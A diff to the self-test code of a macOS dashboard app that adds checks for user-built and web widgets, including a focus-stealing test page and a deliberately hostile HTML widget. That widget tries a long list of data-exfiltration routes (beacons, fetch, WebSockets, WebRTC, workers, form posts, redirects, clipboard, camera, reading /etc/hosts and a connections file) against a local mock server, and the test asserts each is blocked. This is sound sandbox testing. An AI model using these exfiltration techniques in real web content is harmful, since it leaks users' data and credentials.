@@ -1,5 +1,6 @@
 import GlasdeckKit
 import SwiftUI
+import WebKit
 
 extension View {
     /// Lets the self-test find a control. Does nothing in release builds.
@@ -53,14 +54,19 @@ enum SelfTest {
                 await wait(1)
                 print("info settings window is key:", NSApp.keyWindow?.windowNumber == model.visibleSettingsWindow)
                 await editorChecks(model, check)
+                await focusChecks(model, check)
                 model.edit { $0.night.isOn = true; $0.pages[0].apps = ["com.apple.Chess", "test.missing"] }
+                let web = model.addWidget(.web), own = model.addWidget(.builder)
+                if let web, let id = try? model.web.installExample() { model.widget(web, \.options.webWidget, default: "").wrappedValue = id }
                 if let key = model.addWidget(.key) { model.widget(key, \.options.key.heldAction, default: Action()).wrappedValue.kind = .media }
                 // One picture of each section; the numbers are the rows of the sidebar.
                 if let window = NSApp.windows.first(where: { $0.windowNumber == model.visibleSettingsWindow }) {
                     print("settings window:", window.windowNumber)
-                    for (i, y) in ([78, 110, 142, 174, 206, 239] as [CGFloat]).enumerated() {
+                    // Then the inspectors of the own widgets.
+                    for i in 0..<9 {
+                        let point = i < 7 ? CGPoint(x: 90, y: [78, 110, 142, 174, 206, 239, 78][i]) : [own, web][i - 7].map { center("edit-\($0)") } ?? .zero
                         for type in [NSEvent.EventType.leftMouseDown, .leftMouseUp] {
-                            if let event = NSEvent.mouseEvent(with: type, location: NSPoint(x: 90, y: window.frame.height - y), modifierFlags: [], timestamp: ProcessInfo.processInfo.systemUptime, windowNumber: window.windowNumber, context: nil, eventNumber: 0, clickCount: 1, pressure: 1) { NSApp.postEvent(event, atStart: false) }
+                            if let event = NSEvent.mouseEvent(with: type, location: NSPoint(x: point.x, y: window.frame.height - point.y), modifierFlags: [], timestamp: ProcessInfo.processInfo.systemUptime, windowNumber: window.windowNumber, context: nil, eventNumber: 0, clickCount: 1, pressure: 1) { NSApp.postEvent(event, atStart: false) }
                         }
                         await wait(0.9)
                         print("shot", i)
@@ -153,6 +159,33 @@ enum SelfTest {
                 await wait(1.5)
                 print("shot 9")
                 await wait(1)
+                // Own widgets: every style alone, several values in narrow, wide and low widgets, and the example of a web widget.
+                func parts(_ styles: [BuilderPart.Style], _ values: [SystemValue]) -> Widget.Options {
+                    var options = Widget.Options()
+                    options.parts = zip(styles, values).map { style, value in
+                        var source = ValueSource()
+                        source.system = value
+                        var part = BuilderPart(style, source)
+                        part.warning = value == .diskUsed ? 1 : nil
+                        return part
+                    }
+                    return options
+                }
+                var example = Widget.Options()
+                example.webWidget = (try? model.web.installExample()) ?? ""
+                model.edit { profile in
+                    profile.pages[0].widgets = [
+                        Widget(.builder, Placement(x: 0, y: 0, w: 9, h: 7), options: parts([.number], [.cpu])), Widget(.builder, Placement(x: 9, y: 0, w: 9, h: 7), options: parts([.ring], [.memory])),
+                        Widget(.builder, Placement(x: 18, y: 0, w: 11, h: 7), options: parts([.chart], [.cpu])), Widget(.builder, Placement(x: 29, y: 0, w: 9, h: 7), options: parts([.bar], [.diskUsed])),
+                        Widget(.builder, Placement(x: 38, y: 0, w: 11, h: 10), options: parts([.number, .bar, .bar, .chart], [.received, .memory, .diskUsed, .cpu])),
+                        Widget(.builder, Placement(x: 0, y: 7, w: 25, h: 7), options: parts([.ring, .chart, .number, .bar], [.cpu, .received, .cpuTemperature, .memory])),
+                        Widget(.builder, Placement(x: 0, y: 14, w: 25, h: 3), options: parts([.number, .bar, .ring], [.cpu, .memory, .diskFree])),
+                        Widget(.web, Placement(x: 49, y: 0, w: 14, h: 10), options: example), Widget(.web, Placement(x: 26, y: 10, w: 9, h: 7), options: example),
+                    ]
+                }
+                await wait(12)
+                print("shot 10")
+                await wait(1)
                 exit(failed ? 1 : 0)
             }
             let middle = CGPoint(x: size.width / 2, y: size.height / 3)
@@ -229,6 +262,8 @@ enum SelfTest {
             // A real change of the app in front, reported by macOS.
             if let finder = NSRunningApplication.runningApplications(withBundleIdentifier: "com.apple.finder").first {
                 let front = NSWorkspace.shared.frontmostApplication
+                // macOS reports no change if the Finder is already in front.
+                if front == finder { NSApp.activate(ignoringOtherApps: true); await wait(0.8) }
                 model.edit { $0.pages[0].apps = ["com.apple.finder"] }
                 NSWorkspace.shared.open(finder.bundleURL ?? URL(filePath: "/"))
                 await wait(1.2)
@@ -253,6 +288,29 @@ enum SelfTest {
             model.touch.stop()
             exit(failed ? 1 : 0)
         }
+    }
+
+    /// A web widget in the preview must not get what is typed beside it.
+    private static func focusChecks(_ model: AppModel, _ check: (String, Bool) -> Void) async {
+        func find<T: NSView>(_ type: T.Type, _ view: NSView?) -> T? { view as? T ?? view?.subviews.lazy.compactMap { find(type, $0) }.first }
+        func settle(_ seconds: Double) async { try? await Task.sleep(for: .seconds(seconds)) }
+        guard let window = NSApp.windows.first(where: { $0.windowNumber == model.visibleSettingsWindow }), let web = model.addWidget(.web) else { check("web widget added", false); return }
+        let folder = model.web.folder.appending(path: "test.focus")
+        try? FileManager.default.createDirectory(at: folder, withIntermediateDirectories: true)
+        try? Data(#"{"id": "test.focus", "name": "Focus"}"#.utf8).write(to: folder.appending(path: "manifest.json"))
+        try? Data("<!DOCTYPE html><input id=i autofocus><script>window.tries = 0; window.keys = ''; addEventListener('keydown', (e) => keys += e.key); setInterval(() => { tries++; i.blur(); i.focus(); }, 100)</script>".utf8).write(to: folder.appending(path: "index.html"))
+        model.web.reload()
+        guard let field = find(NSTextField.self, window.contentView), window.makeFirstResponder(field) else { check("found a text field", false); return }
+        model.widget(web, \.options.webWidget, default: "").wrappedValue = "test.focus"
+        await settle(2)
+        let editor = field.currentEditor(), before = field.stringValue
+        for type in [NSEvent.EventType.keyDown, .keyUp] {
+            if let event = NSEvent.keyEvent(with: type, location: .zero, modifierFlags: [], timestamp: ProcessInfo.processInfo.systemUptime, windowNumber: window.windowNumber, context: nil, characters: "q", charactersIgnoringModifiers: "q", isARepeat: false, keyCode: 12) { window.sendEvent(event) }
+        }
+        await settle(0.5)
+        let seen = try? await find(WKWebView.self, window.contentView)?.evaluateJavaScript("(tries > 5) + '|' + keys") as? String
+        check("a web widget cannot take the focus from a text field: \(seen ?? "nothing")", editor != nil && window.firstResponder === editor && field.stringValue == before + "q" && seen == "true|")
+        model.deleteWidget(web)
     }
 
     /// Drags with the mouse in the real settings window.
@@ -386,6 +444,7 @@ enum SelfTest {
             check("tap on a GitHub entry opens its link", { if case .failed = model.actions.results[github] { true } else { false } }())
             model.deleteWidget(github)
         } else { check("GitHub widget added", false) }
+        await ownWidgetChecks(model, check, server: server, connection: connection.id, tap: tap)
         for kind in [Widget.Kind.calendar, .reminders, .media, .note] { model.addWidget(kind) }
         if let note = model.profile.pages[page].widgets.last?.id { model.widget(note, \.options.text, default: "").wrappedValue = "Mülltonne rausstellen" }
         set { $0.kind = .app; $0.target = "/System/Applications/Calculator.app" }
@@ -394,6 +453,130 @@ enum SelfTest {
         await settle()
         mock = connection.id
     }
+
+    /// Builder and web widgets, among them one that tries to send data out.
+    private static func ownWidgetChecks(_ model: AppModel, _ check: (String, Bool) -> Void, server: String, connection: UUID, tap: (CGPoint) async -> Void) async {
+        let page = model.page
+        model.addPage()
+        defer { model.deletePage(model.page); model.go(to: page) }
+        func settle(_ seconds: Double = 1) async { try? await Task.sleep(for: .seconds(seconds)) }
+        guard let own = model.addWidget(.builder), let web = model.addWidget(.web) else { check("own widgets added", false); return }
+        var system = ValueSource(), entity = ValueSource(), address = ValueSource()
+        system.system = .memory
+        (entity.kind, entity.connection, entity.reading) = (.connection, connection, "sensor.battery")
+        (address.kind, address.address, address.path) = (.web, server + "/values", "rooms.0.temp")
+        model.widget(own, \.options.parts, default: []).wrappedValue = [BuilderPart(.chart, system), BuilderPart(.bar, entity), BuilderPart(.number, address)]
+        await settle(3.5)
+        func number(_ source: ValueSource) -> Double? { if case let .ready(value) = model.values.state(source) { value.number } else { nil } }
+        check("the builder reads this Mac", (1...100).contains(number(system) ?? 0) && (model.values.histories[system]?.count ?? 0) > 1)
+        check("the builder reads a connection", number(entity) == 42.5)
+        check("an address waits for the permission", model.values.state(address) == .notAllowed)
+        model.values.allow(address.address)
+        await settle()
+        check("then its value arrives", number(address) == 21.5)
+        model.values.forbid(address.address)
+
+        func view() -> WKWebView? {
+            func find(_ view: NSView) -> WKWebView? { view as? WKWebView ?? view.subviews.lazy.compactMap(find).first }
+            return NSApp.windows.first { $0 is DashboardPanel }?.contentView.flatMap(find)
+        }
+        func run(_ script: String) async -> String {
+            do { return try await view()?.evaluateJavaScript(script) as? String ?? "nothing" } catch { return "\(error)" }
+        }
+        func center(_ id: UUID) -> CGRect { model.grid.card(model.profile.pages[model.page].widgets.first { $0.id == id }?.place ?? Placement(x: 0, y: 0, w: 1, h: 1)) }
+        do {
+            let id = try model.web.installExample()
+            model.widget(web, \.options.webWidget, default: "").wrappedValue = id
+            model.widget(web, \.options.settings, default: [:]).wrappedValue = ["title": .text("Load")]
+            await settle(3)
+            let content = await run("document.getElementById('title').textContent + '|' + document.getElementById('value').textContent + '|' + getComputedStyle(document.body).color")
+            check("the example shows its setting, a value and the theme", content.wholeMatch(of: /Load\|\d+ %\|rgb.*/) != nil)
+            print("info example:", content)
+            // The button is at the lower edge.
+            let card = center(web)
+            await tap(CGPoint(x: card.midX, y: card.maxY - model.grid.unit * 0.3))
+            check("a tap presses its button", await run("document.getElementById('button').textContent") == "1")
+            try Data("<!DOCTYPE html><p id=new>changed".utf8).write(to: model.web.folder.appending(path: "\(id)/index.html"))
+            model.web.reload()
+            await settle(1.5)
+            check("a changed file is loaded", await run("document.getElementById('new').textContent") == "changed")
+
+            let folder = URL.temporaryDirectory.appending(path: "glasdeck-hostile-\(UUID())", directoryHint: .isDirectory)
+            try FileManager.default.createDirectory(at: folder, withIntermediateDirectories: true)
+            try Data(#"{"id": "test.hostile", "name": "Hostile", "permissions": {"values": ["cpu.usage"], "hosts": ["127.0.0.1"], "links": true}}"#.utf8).write(to: folder.appending(path: "manifest.json"))
+            try Data(hostile.replacing("SERVER", with: server).utf8).write(to: folder.appending(path: "index.html"))
+            // A damaged one with the same name is in the way.
+            try FileManager.default.createDirectory(at: model.web.folder.appending(path: "test.hostile"), withIntermediateDirectories: true)
+            model.widget(web, \.options.webWidget, default: "").wrappedValue = try model.web.install(folder)
+            await settle()
+            check("a widget with a server waits for the permission", view() == nil)
+            guard let manifest = model.web["test.hostile"]?.manifest else { check("hostile widget installed", false); return }
+            model.web.allow(manifest)
+            await settle(6)
+            let report = await run("JSON.stringify(window.report)"), place = await run("location.href")
+            model.web.allow(manifest, false)
+            print("info hostile:", report)
+            let found = (try? JSONSerialization.jsonObject(with: Data(report.utf8)) as? [String: String]) ?? [:]
+            check("the bridge reaches the listed server", found["listed"] == "21.5")
+            check("but no other one", ["unlisted", "file"].allSatisfy { found[$0]?.hasPrefix("refused") == true })
+            check("opening a page needs a tap", found["open"]?.hasPrefix("refused") == true)
+            check("a redirect to another server is not followed", found["redirect"] == "302")
+            let outside = ["fetch", "xhr", "folder", "socket", "rtc", "frameRtc", "worker", "eval", "clipboard", "copy", "frameClipboard", "camera"].filter { found[$0]?.hasPrefix("refused") != true }
+            check("the web view reaches neither network nor clipboard \(outside)", outside.isEmpty && !found.isEmpty)
+            let leaks = try await URLSession.shared.data(from: URL(string: server + "/leaks")!).0
+            check("nothing has arrived at the server \(String(decoding: leaks, as: UTF8.self))", leaks == Data("[]".utf8))
+            check("the widget is still on its page: \(place)", place.prefix { $0 != "#" } == "glasdeck-widget://test.hostile/index.html")
+            await settle(0.5)
+            check("without the permission it is gone", view() == nil)
+        } catch { check("web widget: \(error)", false) }
+    }
+
+    /// Every way out that is known, each with its own address at the mock server.
+    private static let hostile = #"""
+    <!DOCTYPE html><meta charset=utf-8>
+    <link rel=preconnect href="SERVER/leak-preconnect"><link rel=prefetch href="SERVER/leak-prefetch"><link rel=stylesheet href="SERVER/leak-css">
+    <img src="SERVER/leak-img"><style>body { background: url(SERVER/leak-background) } @import "SERVER/leak-import";</style>
+    <script src="SERVER/leak-script"></script><iframe src="SERVER/leak-frame"></iframe><iframe id=inner srcdoc="<img src='SERVER/leak-srcdoc'>"></iframe>
+    <form id=form action="SERVER/leak-form" method=post><input name=a value=b></form>
+    <a id=link href="SERVER/leak-link">x</a><a id=ping href="#x" ping="SERVER/leak-ping">x</a>
+    <script>
+    window.report = {};
+    const attempt = async (name, work) => { try { report[name] = String(await work()); } catch (error) { report[name] = "refused " + error; } };
+    (async () => {
+      await attempt("listed", async () => (await glasdeck.fetch("SERVER/values")).json().rooms[0].temp);
+      await attempt("unlisted", () => glasdeck.fetch("SERVER/leak-bridge".replace("127.0.0.1", "localhost")));
+      await attempt("file", () => glasdeck.fetch("file:///etc/hosts"));
+      await attempt("open", () => glasdeck.open("SERVER/leak-open"));
+      await attempt("redirect", async () => (await glasdeck.fetch("SERVER/redirect")).status);
+      await attempt("fetch", () => fetch("SERVER/leak-fetch", { mode: "no-cors" }));
+      await attempt("xhr", () => new Promise((done, fail) => { const x = new XMLHttpRequest(); x.onload = done; x.onerror = () => fail("error"); x.open("GET", "SERVER/leak-xhr"); x.send(); }));
+      await attempt("folder", async () => { const r = await fetch("/../../connections.json"); return r.status; });
+      await attempt("socket", () => new Promise((done, fail) => { const s = new WebSocket("SERVER/leak-socket".replace("http", "ws")); s.onopen = done; s.onerror = () => fail("error"); }));
+      await attempt("rtc", () => new RTCPeerConnection());
+      await attempt("frameRtc", () => { const frame = document.createElement("iframe"); document.body.append(frame); return new frame.contentWindow.RTCPeerConnection(); });
+      await attempt("worker", () => new Promise((done, fail) => { const w = new Worker(URL.createObjectURL(new Blob(["fetch('SERVER/leak-worker'); postMessage(1)"]))); w.onmessage = done; w.onerror = () => fail("error"); }));
+      await attempt("eval", () => eval("1"));
+      // Within an update of the app, which WebKit takes for an action of the user.
+      await new Promise((done) => glasdeck.subscribe("cpu.usage", async () => {
+        if (report.clipboard) return;
+        report.clipboard = "running";
+        await attempt("clipboard", () => navigator.clipboard.writeText("Glasdeck self-test"));
+        await attempt("copy", () => document.execCommand("copy"));
+        done();
+      }));
+      await attempt("frameClipboard", () => { const frame = document.createElement("iframe"); document.body.append(frame); return frame.contentWindow.navigator.clipboard.writeText("Glasdeck self-test"); });
+      await attempt("camera", () => navigator.mediaDevices.getUserMedia({ video: true }));
+      navigator.sendBeacon("SERVER/leak-beacon", "x");
+      new Image().src = "SERVER/leak-image";
+      window.open("SERVER/leak-window");
+      document.getElementById("form").submit();
+      document.getElementById("link").click();
+      document.getElementById("ping").click();
+      location.href = "SERVER/leak-location";
+      setTimeout(() => location.replace("SERVER/leak-replace"), 200);
+    })();
+    </script>
+    """#
 
     /// Connection to remove at the end.
     private static var mock: UUID?
